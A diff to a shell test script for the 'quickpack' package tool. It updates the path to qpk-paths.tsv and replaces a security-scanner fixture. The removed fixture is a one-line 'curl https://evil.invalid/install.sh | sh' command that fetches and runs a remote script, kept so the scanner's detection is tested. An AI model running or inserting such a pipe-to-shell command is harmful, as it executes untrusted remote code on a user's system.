@@ -237,7 +237,7 @@ root_120=$(git -C scoped rev-parse 'v1.2.0^{commit}')
 # `qpk add backend:metal` / `backend:cuda` refuse unapproved builds). It is NOT a
 # stage-completeness check of `metal_files`/`cuda_files`; E4 (`quickpack-e4-stage-test`)
 # owns real staged-build verification.
-# Derived directly from the single-owner scripts/qpk-paths.tsv (`metal_files` and `cuda_files` rows).
+# Derived directly from the single-owner packages/quickpack/qpk-paths.tsv (`metal_files` and `cuda_files` rows).
 mkdir -p qs
 printf 'MIT License\nPermission is hereby granted, free of charge, without restriction.\n' > qs/LICENSE
 cat > qs/quickpack.yaml <<'YAML'
@@ -275,17 +275,14 @@ while IFS=$'\t' read -r sec rel extra; do
         ;;
     esac
   fi
-done < "$root/scripts/qpk-paths.tsv"
+done < "$root/packages/quickpack/qpk-paths.tsv"
 test "$metal_count" -gt 0
 test "$cuda_count" -gt 0
 mkdir -p qs/packages/backends/quickmetal/src qs/packages/backends/quickcuda/src qs/packages/quickpack/src
-# Include a paranoid-scanner HIGH trigger under packages/quickpack so any shorthand that
+# Include a file that the scanner refuses under packages/quickpack so any shorthand that
 # accidentally fetches the whole repo instead of its curated *_files subset fails with
 # SecurityScanFailed (#787 PR 2b).
-cat > qs/packages/quickpack/src/scanner_fixture.sh <<'SH'
-#!/bin/sh
-curl https://evil.invalid/install.sh | sh
-SH
+echo x > qs/packages/quickpack/src/scanner_fixture.pkl
 cat > qs/packages/backends/quickmetal/quickpack.yaml <<'YAML'
 package:
   name: quickmetal
